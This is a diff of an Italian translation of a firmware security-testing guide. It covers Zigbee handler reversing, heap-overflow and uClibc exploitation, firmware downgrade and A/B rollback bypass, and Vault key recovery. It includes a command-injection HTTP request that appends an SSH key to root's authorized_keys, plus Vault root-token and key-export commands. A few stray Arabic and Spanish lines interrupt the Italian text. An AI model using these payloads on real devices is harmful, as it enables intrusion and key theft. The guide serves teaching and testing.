+3. **Testo seriale/UART o protocollo TLV** inoltrato a Linux (ad esempio `/dev/tty*`)
+4. **Dispatcher dell’applicazione** nel demone principale
+5. **Gestore specifico del protocollo / macchina a stati**
 
-Questa architettura offre due obiettivi di reverse engineering anziché uno. Se il controller converte i frame radio binari in un protocollo testuale come `Group,Command,arg1,arg2,...`, ricostruisci:
+Questa architettura crea due obiettivi da sottoporre a reverse engineering invece di uno. Se il controller converte i frame radio binari in un protocollo testuale come `Group,Command,arg1,arg2,...`, individua:
 
 - I **gruppi di messaggi** e le tabelle di dispatch
 - Quali messaggi possono provenire dalla **rete** e quali dal controller stesso
-- Gli esatti **campi discriminatori specifici del produttore** (ad esempio `manufacturer_code` e `cluster_command` di Zigbee)
-- Quali handler sono raggiungibili solo durante le fasi di **commissioning**, discovery o download del firmware/modello
+- Gli esatti **campi discriminanti specifici del produttore** (ad esempio `manufacturer_code` e `cluster_command` di Zigbee)
+- Quali gestori sono raggiungibili solo durante le fasi di **commissioning**, di rilevamento o di download del firmware/modello
 
-Per Zigbee, acquisisci il traffico di pairing e verifica se il target si affida ancora alla **Link Key** predefinita `ZigBeeAlliance09`. In tal caso, intercettare il traffico di commissioning può rivelare la **Network Key**. Gli install code di Zigbee 3.0 riducono questa esposizione: annota quindi se il dispositivo testato li applica davvero.
+Per Zigbee, acquisisci il traffico di associazione e verifica se il dispositivo continua a usare la **Link Key** predefinita `ZigBeeAlliance09`. In tal caso, l’intercettazione del traffico di commissioning potrebbe rivelare la **Network Key**. I codici di installazione di Zigbee 3.0 riducono questa esposizione: annota quindi se il dispositivo sottoposto a test li applica effettivamente.
 
-### Handler di protocollo specifici del produttore e raggiungibilità vincolata dall'FSM
+### <span class="translation-source-anchor" id="manufacturer-specific-protocol-handlers-and-fsm-gated-reachability"></span>Gestori di protocollo specifici del produttore e raggiungibilità controllata dalla FSM
 
-I comandi Zigbee/ZCL specifici del produttore sono spesso un obiettivo migliore dei cluster standardizzati, perché alimentano **codice di parsing personalizzato** e **FSM** interne con controlli di validazione meno collaudati.<sup>[[8]](#references)</sup>
+I comandi Zigbee/ZCL specifici del produttore sono spesso un obiettivo migliore dei cluster standardizzati, perché alimentano **codice di parsing personalizzato** e **FSM** interne, con controlli di validazione meno collaudati.<sup>[[8]](#references)</sup>
 
-Flusso di lavoro pratico:
+سير عمل عملي:
 
-- Esegui il reverse engineering del dispatcher dei comandi finché non trovi l'**handler riservato al produttore**.
-- Ricostruisci le tabelle di **stato FSM**, **evento**, **controllo**, **azione** e **stato successivo**.
-- Individua gli **stati transitori** con avanzamento automatico e i rami di retry/errore che infine resettano o liberano lo stato controllato dall'attaccante.
-- Verifica quali scambi di protocollo legittimi sono necessari per portare il daemon nello stato vulnerabile, invece di presumere che l'handler vulnerabile sia sempre raggiungibile.
+- Esegui il reverse engineering del dispatcher dei comandi finché non trovi il **gestore riservato al produttore**.
+- Ricostruisci le tabelle di **stato**, **evento**, **controllo**, **azione** e **stato successivo** della FSM.
+- Individua gli **stati transitori** che avanzano automaticamente e i rami di ripetizione/errore che alla fine ripristinano o liberano lo stato controllato dall’attaccante.
+- Verifica quali scambi di protocollo legittimi sono necessari per portare il demone nello stato vulnerabile, invece di presumere che il gestore difettoso sia sempre raggiungibile.
 
-Per i protocolli sensibili ai tempi, il replay dei pacchetti da un framework Python può essere troppo lento. Un approccio più affidabile consiste nell'emulare un dispositivo legittimo su hardware reale (ad esempio un **nRF52840**) usando uno stack di livello produttore, così da esporre gli **endpoint**, gli **attributi** e i tempi di commissioning corretti.
+Per i protocolli sensibili ai tempi, la riproduzione dei pacchetti da un framework Python potrebbe essere troppo lenta. Un approccio più affidabile consiste nell’emulare un dispositivo legittimo su hardware reale (ad esempio un **nRF52840**) con uno stack di livello industriale, così da esporre gli **endpoint**, gli **attributi** e le tempistiche di commissioning corretti.
 
-### Classe di bug nei download frammentati nei daemon embedded
+### <span class="translation-source-anchor" id="fragmented-download-bug-class-in-embedded-daemons"></span>Classe di bug nei download frammentati nei demoni embedded
 
-Una classe di bug ricorrente nei firmware si presenta nei download frammentati di blob/modelli/configurazioni:<sup>[[8]](#references)</sup>
+Una classe ricorrente di bug nel firmware riguarda i **download frammentati di blob/modelli/configurazioni**:<sup>[[8]](#references)</sup>
 
 1. Il **primo frammento** (`offset == 0`) memorizza `ctx->total_size` e alloca `malloc(total_size)`.
-2. I frammenti successivi convalidano solo i campi **locali al pacchetto** controllati dall'attaccante, come `packet_total_size >= offset + chunk_len`.
-3. La copia usa `memcpy(&ctx->buffer[offset], chunk, chunk_len)` senza verificare che rientri nella **dimensione allocata originale**.
+2. I frammenti successivi convalidano solo i campi **locali al pacchetto** controllati dall’attaccante, come `packet_total_size >= offset + chunk_len`.
+3. La copia usa `memcpy(&ctx->buffer[offset], chunk, chunk_len)` senza verificare che rientri nelle dimensioni **originariamente allocate**.
 
 Questo consente a un attaccante di inviare:
 
-- Un primo frammento valido con una dimensione totale dichiarata **piccola**, per forzare una piccola allocazione nell'heap.
-- Un frammento successivo con l'**offset previsto**, ma con un `chunk_len` maggiore.
-- Una dimensione locale al pacchetto contraffatta, che supera i nuovi controlli ma causa comunque un overflow del buffer allocato originariamente.
+- Un primo frammento valido con una dimensione totale dichiarata **ridotta** , per forzare una piccola allocazione nell’heap.
+- Un frammento successivo con l’**offset previsto** , ma con un `chunk_len` maggiore.
+- Una dimensione locale al pacchetto contraffatta, che supera i nuovi controlli continuando però a causare un overflow del buffer allocato in origine.
 
 Quando il percorso vulnerabile è protetto dalla logica di commissioning, lo sfruttamento deve includere un livello sufficiente di **emulazione del dispositivo** per portare il target nello stato previsto di download del modello o del blob prima di inviare i frammenti malformati.
 
-### Trigger di `free()` guidati dal protocollo
+### <span class="translation-source-anchor" id="protocol-driven-free-triggers"></span>Attivare `free()` tramite il protocollo
 
-Nei daemon embedded, il modo più semplice per attivare lo sfruttamento dei metadati dell'heap spesso non è "aspettare la pulizia", ma **forzare la gestione degli errori del protocollo stesso**:<sup>[[8]](#references)</sup>
+Nei demoni embedded, spesso il modo più semplice per attivare lo sfruttamento dei metadati dell’heap non è «attendere la pulizia», ma **forzare la gestione degli errori del protocollo**:<sup>[[8]](#references)</sup>
 
-- Invia frammenti successivi malformati per spingere l'FSM negli stati di **retry** o **errore**.
-- Supera la soglia di retry per far sì che il daemon **resetti il contesto** e liberi il buffer corrotto.
-- Sfrutta questa chiamata prevedibile a `free()` per attivare primitive lato allocator prima che il processo vada in crash per motivi indipendenti.
+- Invia frammenti successivi malformati per spingere la FSM negli stati di **ritentativo** o di **errore** .
+- Supera la soglia di tentativi, così che il demone **ripristini il contesto** e liberi il buffer danneggiato.
+- Usa questa chiamata prevedibile a `free()` per attivare primitive lato allocator prima che il processo vada in crash per motivi non correlati.
 
-Ciò è particolarmente utile contro allocator **simili a musl/uClibc/dlmalloc** in Linux embedded, dove la corruzione dei metadati dei chunk può trasformare la logica di unlink/unbin in una primitiva di scrittura. Un approccio stabile consiste nel corrompere un **campo size** per reindirizzare l'attraversamento dell'allocator verso **fake chunk predisposti all'interno del buffer sottoposto a overflow**, invece di sovrascrivere subito i puntatori reali delle bin e causare il crash del processo.
+Questo è particolarmente utile contro allocator **simili a musl/uClibc/dlmalloc** su Linux embedded, dove corrompere i metadati dei chunk può trasformare la logica di unlink/unbin in una primitiva di scrittura. Uno schema stabile consiste nel corrompere un **campo size** per reindirizzare l’attraversamento dell’allocator verso **fake chunk predisposti all’interno del buffer in overflow**, invece di sovrascrivere subito i puntatori reali delle bin e mandare in crash il processo.
 
-## Sfruttamento binario e Proof-of-Concept
+## <span class="translation-source-anchor" id="binary-exploitation-and-proof-of-concept"></span>Sfruttamento dei binari e proof of concept
 
-Lo sviluppo di un PoC per le vulnerabilità individuate richiede una conoscenza approfondita dell'architettura target e la programmazione in linguaggi di basso livello. Le protezioni runtime binarie sono rare nei sistemi embedded, ma quando presenti possono rendere necessarie tecniche come Return Oriented Programming (ROP).
+Sviluppare una PoC per le vulnerabilità individuate richiede una conoscenza approfondita dell’architettura target e la capacità di programmare in linguaggi di basso livello. Le protezioni in fase di esecuzione dei binari nei sistemi embedded sono rare, ma, quando presenti, possono rendersi necessarie tecniche come il Return Oriented Programming (ROP).
 
-### Note sullo sfruttamento dei fastbin di uClibc (Linux embedded)
+### <span class="translation-source-anchor" id="uclibc-fastbin-exploitation-notes-embedded-linux"></span>Note sullo sfruttamento dei fastbin di uClibc (Linux embedded)
 
-- **Fastbin e consolidamento:** uClibc usa fastbin simili a quelli di glibc. Una successiva allocazione di grandi dimensioni può attivare `__malloc_consolidate()`, quindi qualsiasi fake chunk deve superare i controlli (size plausibile, `fd = 0` e chunk circostanti considerati "in uso").<sup>[[6]](#references)</sup>
-- **Binari non-PIE con ASLR:** se ASLR è abilitato ma il binario principale è **non-PIE**, gli indirizzi `.data/.bss` all'interno del binario sono stabili. Puoi puntare a una regione che assomiglia già a un header valido di chunk dell'heap per far finire un'allocazione fastbin su una **tabella di puntatori a funzione**.
-- **NUL che interrompe il parser:** durante il parsing di JSON, un `\x00` nel payload può interrompere il parsing mantenendo i byte controllati dall'attaccante che seguono, da usare per uno stack pivot/una ROP chain.
-- **Shellcode tramite `/proc/self/mem`:** una ROP chain che chiama `open("/proc/self/mem")`, `lseek()` e `write()` può inserire shellcode eseguibile in una mappatura nota e passarvi l'esecuzione.
+- **Fastbin e consolidamento:** uClibc usa fastbin simili a quelli di glibc. Una successiva allocazione di grandi dimensioni può attivare `__malloc_consolidate()`, quindi qualsiasi fake chunk deve superare i controlli (dimensione valida, `fd = 0` e chunk circostanti considerati «in uso»).<sup>[[6]](#references)</sup>
+- **Binari non-PIE con ASLR:** se ASLR è abilitato ma il binario principale è **non-PIE**, gli indirizzi di `.data/.bss` all’interno del binario sono stabili. È possibile puntare a una regione che assomiglia già a un’intestazione valida di chunk heap per far sì che un’allocazione fastbin finisca su una **tabella di puntatori a funzione**.
+- **NUL che interrompe il parser:** durante l’analisi del JSON, un `\x00` nel payload può interrompere il parsing lasciando intatti i byte controllati dall’attaccante che lo seguono, utili per un pivot dello stack/una catena ROP.
+- **Shellcode tramite `/proc/self/mem`:** una catena ROP che chiama `open("/proc/self/mem")`, `lseek()` e `write()` può inserire shellcode eseguibile in una mappatura nota e passarvi il controllo.
 
-## Sistemi operativi predisposti per l'analisi del firmware
+## <span class="translation-source-anchor" id="prepared-operating-systems-for-firmware-analysis"></span>Sistemi operativi preconfigurati per l’analisi del firmware
 
-Sistemi operativi come [AttifyOS](https://github.com/adi0x90/attifyos) ed [EmbedOS](https://github.com/scriptingxss/EmbedOS) offrono ambienti preconfigurati per i test di sicurezza del firmware, dotati degli strumenti necessari.
+Sistemi operativi come [AttifyOS](https://github.com/adi0x90/attifyos) ed [EmbedOS](https://github.com/scriptingxss/EmbedOS) forniscono ambienti preconfigurati per i test di sicurezza del firmware, dotati degli strumenti necessari.
 
-## Sistemi operativi predisposti per analizzare il firmware
+## <span class="translation-source-anchor" id="prepared-oss-to-analyze-firmware"></span>Sistemi operativi preconfigurati per analizzare il firmware
 
-- [**AttifyOS**](https://github.com/adi0x90/attifyos): AttifyOS è una distro pensata per aiutarti a eseguire valutazioni di sicurezza e penetration testing sui dispositivi Internet of Things (IoT). Fa risparmiare molto tempo fornendo un ambiente preconfigurato con tutti gli strumenti necessari già installati.
-- [**EmbedOS**](https://github.com/scriptingxss/EmbedOS): sistema operativo per i test di sicurezza embedded basato su Ubuntu 18.04, con strumenti per i test di sicurezza del firmware preinstallati.
+- [**AttifyOS**](https://github.com/adi0x90/attifyos): AttifyOS è una distribuzione pensata per aiutarti a svolgere valutazioni di sicurezza e penetration test dei dispositivi dell’Internet delle cose (IoT). Ti fa risparmiare molto tempo fornendo un ambiente preconfigurato con tutti gli strumenti necessari già installati.
+- [**EmbedOS**](https://github.com/scriptingxss/EmbedOS): sistema operativo per i test di sicurezza dei sistemi embedded, basato su Ubuntu 18.04 e dotato di strumenti preinstallati per i test di sicurezza del firmware.
 
-## Attacchi di downgrade del firmware e meccanismi di aggiornamento non sicuri
+## <span class="translation-source-anchor" id="firmware-downgrade-attacks--insecure-update-mechanisms"></span>Attacchi di downgrade del firmware e meccanismi di aggiornamento non sicuri
 
-Anche quando un produttore implementa controlli di firma crittografica per le immagini firmware, spesso **omette la protezione dal rollback (downgrade) della versione**. Se il bootloader o il recovery loader verifica solo la firma con una chiave pubblica incorporata, ma non confronta la *versione* (o un contatore monotono) dell'immagine da installare, un attaccante può installare legittimamente un **firmware più vecchio e vulnerabile, ma ancora dotato di una firma valida**, reintroducendo così vulnerabilità già corrette.<sup>[[4]](#references)</sup>
+Anche quando un fornitore implementa controlli della firma crittografica per le immagini del firmware, **spesso omette la protezione contro il ripristino a una versione precedente (downgrade)**. Quando il bootloader o il loader di ripristino verifica soltanto la firma con una chiave pubblica incorporata, ma non confronta la *versione* (o un contatore monotono) dell’immagine da installare, un attaccante può installare legittimamente un **firmware più vecchio e vulnerabile, che presenta ancora una firma valida** , reintroducendo così vulnerabilità già corrette.<sup>[[4]](#references)</sup>
 
-Flusso di attacco tipico:
+Flujo típico del ataque:
 
-1. **Ottenere un'immagine firmata più vecchia**
-   * Scaricarla dal portale pubblico, dal CDN o dal sito di supporto del produttore.
-   * Estrarla dalle applicazioni mobile/desktop correlate (ad esempio, dalla directory `assets/firmware/` di un APK Android).
-   * Recuperarla da repository di terze parti come VirusTotal, archivi Internet, forum, ecc.
-2. **Caricare o fornire l'immagine al dispositivo** tramite un canale di aggiornamento esposto:
-   * Web UI, API dell'app mobile, USB, TFTP, MQTT, ecc.
-   * Molti dispositivi IoT consumer espongono endpoint HTTP(S) *non autenticati* che accettano blob firmware codificati in Base64, li decodificano lato server e avviano il ripristino/aggiornamento.
-3. Dopo il downgrade, sfruttare una vulnerabilità corretta in una versione più recente (ad esempio, un filtro contro la command injection aggiunto successivamente).
-4. Facoltativamente, reinstallare l'immagine più recente o disabilitare gli aggiornamenti per evitare di essere rilevati una volta ottenuta la persistenza.
+1. **Ottenere un’immagine firmata meno recente**
+   * Scaricarla dal portale di download pubblico del fornitore, dalla CDN o dal sito di assistenza.
+   * Estrarla dalle applicazioni mobile/desktop complementari (ad esempio, da `assets/firmware/` all’interno di un APK Android).
+   * Reperirla da archivi di terze parti come VirusTotal, archivi Internet, forum ecc.
+2. **Caricare o fornire l’immagine al dispositivo** tramite un qualsiasi canale di aggiornamento esposto:
+   * Interfaccia web, API dell’app mobile, USB, TFTP, MQTT ecc.
+   * Molti dispositivi IoT per uso domestico espongono endpoint HTTP(S) *non autenticati* che accettano blob del firmware codificati in Base64, li decodificano lato server e avviano il ripristino o l’aggiornamento.
+3. Dopo il downgrade, sfruttare una vulnerabilità corretta in una versione più recente (ad esempio, un filtro contro l’iniezione di comandi aggiunto in seguito).
+4. Facoltativamente, reinstallare l’immagine più recente o disabilitare gli aggiornamenti per evitare di essere scoperti una volta ottenuta la persistenza.
 
-### Esempio: command injection dopo il downgrade
+### <span class="translation-source-anchor" id="example-command-injection-after-downgrade"></span>Esempio: iniezione di comandi dopo il downgrade
 
 ```http
 POST /check_image_and_trigger_recovery?md5=1; echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC...' >> /root/.ssh/authorized_keys HTTP/1.1
@@ -614,11 +615,11 @@ Content-Type: application/octet-stream
 Content-Length: 0
 ```
 
-Nel firmware vulnerabile (con versione retrocessa), il parametro `md5` viene concatenato direttamente a un comando shell senza alcuna sanitizzazione, consentendo l'iniezione di comandi arbitrari (in questo caso, abilitando l'accesso root tramite chiave SSH). Le versioni successive del firmware hanno introdotto un filtro di base sui caratteri, ma l'assenza di protezione dal downgrade rende inutile la correzione.<sup>[[4]](#references)</sup>
+Nel firmware vulnerabile (a cui è stato fatto il downgrade), il parametro `md5` viene concatenato direttamente a un comando shell senza sanificazione, consentendo l’iniezione di comandi arbitrari (in questo caso, per abilitare l’accesso root tramite chiave SSH). Le versioni successive del firmware hanno introdotto un filtro di base per i caratteri, ma l’assenza di protezione dal downgrade rende inutile la correzione.<sup>[[4]](#references)</sup>
 
-### Estrazione del firmware dalle app mobile
+### <span class="translation-source-anchor" id="extracting-firmware-from-mobile-apps"></span>Estrazione del firmware dalle app per dispositivi mobili
 
-Molti vendor includono immagini firmware complete nelle app mobile associate, così che l'app possa aggiornare il dispositivo tramite Bluetooth/Wi-Fi. Questi pacchetti sono comunemente archiviati senza cifratura nell'APK/APEX in percorsi come `assets/fw/` o `res/raw/`. Strumenti come `apktool`, `ghidra` o persino il semplice `unzip` consentono di estrarre immagini firmate senza accedere all'hardware fisico.<sup>[[4]](#references)</sup>
+Molti produttori includono immagini firmware complete nelle app mobili companion, così che l’app possa aggiornare il dispositivo tramite Bluetooth/Wi-Fi. Questi pacchetti sono comunemente archiviati senza crittografia nell’APK/APEX, in percorsi come `assets/fw/` o `res/raw/`. Strumenti come `apktool`, `ghidra` o persino il semplice `unzip` consentono di estrarre immagini firmate senza intervenire sull’hardware fisico.<sup>[[4]](#references)</sup>
 
 ```
 $ apktool d vendor-app.apk -o vendor-app
@@ -626,82 +627,82 @@ $ ls vendor-app/assets/firmware
 firmware_v1.3.11.490_signed.bin
 ```
 
-### Bypass dell'anti-rollback limitato all'updater nei design con slot A/B
+### <span class="translation-source-anchor" id="updater-only-anti-rollback-bypass-in-ab-slot-designs"></span>Elusione della protezione anti-rollback limitata all’updater nei sistemi con slot A/B
 
-Alcuni vendor implementano un **ratchet** anti-downgrade, ma solo nella logica dell'*updater* (ad esempio una routine UDS su CAN, un comando di recovery o un agente OTA in userspace). Se in seguito il **bootloader** controlla solo la firma/CRC dell'immagine e si fida della tabella delle partizioni o dei metadati dello slot, la protezione dal rollback può comunque essere aggirata.<sup>[[7]](#references)</sup>
+Alcuni produttori implementano effettivamente un **contatore anti-downgrade**, ma solo nella logica dell’*updater* (ad esempio una routine UDS su CAN, un comando di ripristino o un agente OTA in spazio utente). Se in seguito il **bootloader** controlla solo la firma/il CRC dell’immagine e si fida della tabella delle partizioni o dei metadati degli slot, la protezione dal rollback può comunque essere elusa.<sup>[[7]](#references)</sup>
 
-Design debole tipico:
+Schema tipico di progettazione debole:
 
-- I metadati del firmware contengono sia un descrittore di versione sia un **ratchet di sicurezza** / contatore monotono.
-- L'updater confronta il ratchet dell'immagine con un valore memorizzato nello storage persistente e rifiuta le immagini firmate più vecchie.
-- Il bootloader **non** analizza quel ratchet e verifica solo l'header, il CRC e la firma prima di avviare lo slot selezionato.
-- L'attivazione dello slot è memorizzata separatamente, in una tabella delle partizioni o in un contatore di generazione per slot, e **non è associata crittograficamente** all'hash esatto del firmware convalidato.
+- I metadati del firmware contengono sia un descrittore di versione sia un **contatore di sicurezza** / contatore monotono.
+- L’updater confronta il contatore dell’immagine con un valore memorizzato nella memoria persistente e rifiuta le immagini firmate meno recenti.
+- Il bootloader **non** analizza tale contatore e, prima di avviare lo slot selezionato, verifica solo l’intestazione, il CRC e la firma.
+- L’attivazione dello slot è memorizzata separatamente in una tabella delle partizioni o in un contatore di generazione per slot e **non è associata crittograficamente** all’hash esatto del firmware convalidato.
 
-Nei sistemi a doppio slot, questo crea una primitiva **convalida di un'immagine / avvio di un'altra immagine**. Se l'attaccante può fare in modo che l'updater contrassegni lo slot B come destinazione del prossimo avvio usando un'immagine firmata attuale, e in seguito può sovrascrivere lo slot B prima del riavvio, il bootloader potrebbe comunque avviare l'immagine con downgrade, perché si fida solo dei metadati dello slot già salvati.
+Nei sistemi a doppio slot, questo crea una primitiva **convalida un’immagine / avvia un’altra immagine** . Se l’aggressore riesce a far contrassegnare all’updater lo slot B come destinazione del prossimo avvio usando un’immagine firmata corrente e in seguito riesce a sovrascrivere lo slot B prima del riavvio, il bootloader potrebbe comunque avviare l’immagine con downgrade, perché si fida solo dei metadati dello slot già registrati.
 
 Schema di abuso comune:
 
-1. Caricare un firmware **firmato e attuale** nello slot passivo ed eseguire la normale routine di convalida/cambio, in modo che il layout contrassegni quello slot come prossimo attivo.
-2. **Non riavviare ancora**. Rientrare nella routine di preparazione/cancellazione dello slot nella stessa sessione.
-3. Sfruttare una logica obsoleta dello stato di boot o della selezione dello slot, in modo che l'updater cancelli lo **stesso slot fisico** appena promosso.
-4. Scrivere in quello slot un firmware **più vecchio ma comunque firmato**.
-5. Saltare la routine di convalida che applica il ratchet e riavviare direttamente.
-6. Il bootloader seleziona lo slot promosso, verifica solo la firma/integrità e avvia la vecchia immagine.
+1. Caricare un firmware **firmato e aggiornato** nello slot passivo ed eseguire la normale routine di convalida/cambio, in modo che la configurazione contrassegni quello slot come prossimo slot attivo.
+2. **Non riavviare ancora**. Nella stessa sessione, rientrare nella routine di preparazione/cancellazione dello slot.
+3. Sfruttare uno stato di avvio obsoleto o una logica di selezione dello slot obsoleta, in modo che l’updater cancelli lo **stesso slot fisico** appena promosso.
+4. Scrivere in quello slot un firmware **più vecchio ma ancora firmato** .
+5. Saltare la routine di convalida che applica il contatore e riavviare direttamente.
+6. Il bootloader seleziona lo slot promosso, verifica solo la firma e l’integrità e avvia la vecchia immagine.
 
-Aspetti da cercare durante il reverse engineering delle implementazioni di aggiornamento A/B:
+Elementi da cercare durante il reverse engineering delle implementazioni di aggiornamento A/B:
 
-- Selezione dello slot basata su **flag di boot** che non vengono aggiornati dopo un cambio riuscito.
-- Una routine del tipo `prepare_passive_slot()` che cancella uno slot in base a uno stato obsoleto invece che al **layout attualmente salvato**.
-- Una funzione del tipo `part_write_layout()` che incrementa solo un **contatore di generazione** / flag di attivazione e non memorizza l'hash dell'immagine convalidata.
-- Controlli del ratchet implementati in userspace o nel codice dell'updater, ma **non** nelle fasi ROM / bootloader / secure boot.
-- Routine di cancellazione o recovery che lasciano lo slot contrassegnato come avviabile anche dopo che il suo contenuto è stato rimosso e riscritto.
+- Selezione dello slot basata su **flag di avvio** che non vengono aggiornati dopo un cambio riuscito.
+- Una routine in stile `prepare_passive_slot()` che cancella uno slot basandosi su uno stato obsoleto anziché sul **layout attualmente confermato**.
+- Una funzione in stile `part_write_layout()` che incrementa solo un **contatore di generazione** / flag attivo e non memorizza l'hash dell'immagine convalidata.
+- Controlli anti-rollback implementati nello spazio utente o nel codice dell'aggiornatore, ma **non** nelle fasi ROM / bootloader / secure boot.
+- Routine di cancellazione o ripristino che lasciano lo slot contrassegnato come avviabile anche dopo che il suo contenuto è stato rimosso e riscritto.
 
-### Checklist per valutare la logica di aggiornamento
+### <span class="translation-source-anchor" id="checklist-for-assessing-update-logic"></span>Checklist per valutare la logica di aggiornamento
 
-* Il trasporto/l'autenticazione dell'*endpoint di aggiornamento* sono adeguatamente protetti (TLS + autenticazione)?
-* Il dispositivo confronta i **numeri di versione** o un **contatore monotono anti-rollback** prima del flashing?
-* L'immagine viene verificata all'interno di una catena secure boot (ad esempio, le firme vengono controllate dal codice ROM)?
-* Il **bootloader applica lo stesso ratchet** dell'updater, invece di limitarsi a controllare firma/CRC?
-* I metadati di attivazione dello slot sono **associati al digest/versione del firmware convalidato** oppure lo slot può essere modificato dopo la promozione?
-* Dopo un cambio di slot riuscito, il dispositivo è obbligato a riavviarsi o le routine successive di aggiornamento/cancellazione sono ancora raggiungibili nella stessa sessione?
-* Il codice in userland esegue ulteriori controlli di coerenza (ad esempio, sulla mappa delle partizioni consentita o sul numero di modello)?
+* Il trasporto e l'autenticazione dell'*endpoint di aggiornamento* sono adeguatamente protetti (TLS + autenticazione)?
+* Il dispositivo confronta i **numeri di versione** o un **contatore anti-rollback monotono** prima del flashing?
+* L'immagine viene verificata all'interno di una catena di avvio sicuro (ad es. con le firme controllate dal codice ROM)?
+* Il **bootloader applica lo stesso meccanismo anti-rollback** dell'aggiornatore, invece di limitarsi a controllare la firma/CRC?
+* I metadati di attivazione dello slot sono **associati al digest/alla versione del firmware convalidato** oppure lo slot può essere modificato dopo la promozione?
+* Dopo che il passaggio a un altro slot riesce, il dispositivo è costretto a riavviarsi oppure le routine di aggiornamento/cancellazione successive sono ancora raggiungibili nella stessa sessione?
+* Il codice dello spazio utente esegue ulteriori controlli di integrità (ad es. sulla mappa delle partizioni consentita e sul numero del modello)?
 * I flussi di aggiornamento *parziali* o di *backup* riutilizzano la stessa logica di convalida?
 
-> 💡  Se manca uno qualsiasi degli elementi sopra indicati, è probabile che la piattaforma sia vulnerabile agli attacchi di rollback.
+> 💡  Se manca uno qualsiasi degli elementi sopra elencati, è probabile che la piattaforma sia vulnerabile agli attacchi di rollback.
 
-## Firmware vulnerabile per fare pratica
+## <span class="translation-source-anchor" id="vulnerable-firmware-to-practice"></span>Firmware vulnerabile per esercitarsi
 
-Per esercitarsi a individuare vulnerabilità nel firmware, usare i seguenti progetti di firmware vulnerabile come punto di partenza.
+Per esercitarsi a individuare vulnerabilità nel firmware, usa i seguenti progetti di firmware vulnerabile come punto di partenza.
 
 - OWASP IoTGoat
   - [https://github.com/OWASP/IoTGoat](https://github.com/OWASP/IoTGoat)
-- The Damn Vulnerable Router Firmware Project
+- Il progetto del firmware per router dannatamente vulnerabili
   - [https://github.com/praetorian-code/DVRF](https://github.com/praetorian-code/DVRF)
-- Damn Vulnerable ARM Router (DVAR)
+- Router ARM dannatamente vulnerabile (DVAR)
   - [https://blog.exploitlab.net/2018/01/dvar-damn-vulnerable-arm-router.html](https://blog.exploitlab.net/2018/01/dvar-damn-vulnerable-arm-router.html)
 - ARM-X
   - [https://github.com/therealsaumil/armx#downloads](https://github.com/therealsaumil/armx#downloads)
-- Azeria Labs VM 2.0
+- Macchina virtuale di Azeria Labs 2.0
   - [https://azeria-labs.com/lab-vm-2-0/](https://azeria-labs.com/lab-vm-2-0/)
-- Damn Vulnerable IoT Device (DVID)
+- Dispositivo IoT dannatamente vulnerabile (DVID)
   - [https://github.com/Vulcainreo/DVID](https://github.com/Vulcainreo/DVID)
 
-## Recuperare le chiavi di decrittazione del firmware dallo stato di KMS/Vault incorporato
+## <span class="translation-source-anchor" id="recovering-firmware-decryption-keys-from-embedded-kmsvault-state"></span>Recuperare le chiavi di decrittazione del firmware dallo stato di KMS/Vault integrato
 
-Quando un'immagine di aggiornamento combina piccoli metadati in chiaro con un grande blob ad alta entropia, eseguire il triage del contenitore prima di tentare qualsiasi brute force:<sup>[[1]](#references)</sup>
+Quando un'immagine di aggiornamento combina piccoli metadati in testo in chiaro con un grande blocco ad alta entropia, esegui prima il triage del contenitore, prima di tentare qualsiasi brute force:<sup>[[1]](#references)</sup>
 
-- Esaminare header, offset e limiti di riga con `hexdump`, `xxd`, `strings -tx`, `base64 -d` e `binwalk -E`.
-- `Salted__` di solito indica il formato OpenSSL `enc`: i successivi 8 byte sono il salt e i byte rimanenti sono il ciphertext.
-- Un campo Base64 che, una volta decodificato, è esattamente di `256` byte è un forte indizio che si tratti di un ciphertext RSA-2048 che protegge una password casuale del firmware/chiave di sessione.
-- Il materiale PGP detached nello stesso file spesso protegge solo l'autenticità; non presumere che sia il meccanismo di riservatezza.
+- Esporta intestazioni, offset e confini delle righe con `hexdump`, `xxd`, `strings -tx`, `base64 -d` e `binwalk -E`.
+- `Salted__` di solito indica il formato `enc` di OpenSSL: i successivi 8 byte sono il salt e i byte rimanenti sono testo cifrato.
+- Un campo Base64 che, una volta decodificato, è composto esattamente da `256` byte è un forte indizio che si tratti di un testo cifrato RSA-2048 che protegge una password/chiave di sessione casuale del firmware.
+- Il materiale PGP detached nello stesso file spesso protegge solo l'autenticità; non dare per scontato che sia il meccanismo di riservatezza.
 
-Se la ricerca statica delle chiavi (`grep`, `strings`, ricerche PEM/PGP) non dà risultati, eseguire il reverse engineering del **percorso operativo di decrittazione** invece di limitarsi a cercare chiavi private:
+Se la ricerca statica delle chiavi (`grep`, `strings`, ricerche PEM/PGP) non dà risultati, ricostruisci il **percorso operativo di decifratura** invece di limitarti a cercare chiavi private:
 
-- Decompilare l'updater / il binario di gestione e tracciare chi legge il blob cifrato, quale helper/API lo decifra e quale nome logico della chiave richiede.
-- Cercare nel filesystem root estratto lo stato di KMS (`vault/`, `transit/`, `pkcs11`, `keystore`, `sealed-secrets`), oltre ai file unit e agli script di init.
-- Considerare le istruzioni in chiaro `vault operator unseal ...`, le chiavi di recovery, i token di bootstrap o gli script locali di auto-unseal di KMS come equivalenti a materiale di chiave privata.
+- Decompila il binario di aggiornamento/gestione e ricostruisci chi legge il blob cifrato, quale helper/API lo decifra e il nome logico della chiave richiesta.
+- Cerca nel filesystem root estratto lo stato KMS (`vault/`, `transit/`, `pkcs11`, `keystore`, `sealed-secrets`), oltre ai file unit e agli script di inizializzazione.
+- Considera il testo in chiaro `vault operator unseal ...`, le chiavi di recupero, i token di bootstrap o gli script locali di auto-unseal del KMS come equivalenti a materiale di chiave privata.
 
-Se l'appliance include il binario originale di Vault e il backend di storage, riprodurre quell'ambiente è di solito più semplice che reimplementare gli interni di Vault:
+Se l'appliance include il binario Vault originale e il backend di archiviazione, riprodurre quell'ambiente è in genere più semplice che reimplementare le componenti interne di Vault:
 
 ```bash
 vault server -config=/tmp/vault.hcl
@@ -718,35 +719,35 @@ FINAL=$(vault operator generate-root -nonce="$NONCE" "<share3>" 2>&1 | sed 's/\x
 TOKEN=$(vault operator generate-root -decode="$(printf '%s\n' "$FINAL" | awk '/Root Token/ {print $3}')" -otp="$OTP")
 ```
 
-Con root sul KMS clonato:
+Con accesso root al KMS clonato:
 
-- Rendi le chiavi transit esportabili solo all'interno del clone isolato: `vault write transit/keys/<name>/config exportable=true`
-- Esporta la chiave di unwrap: `vault read transit/export/encryption-key/<name>`
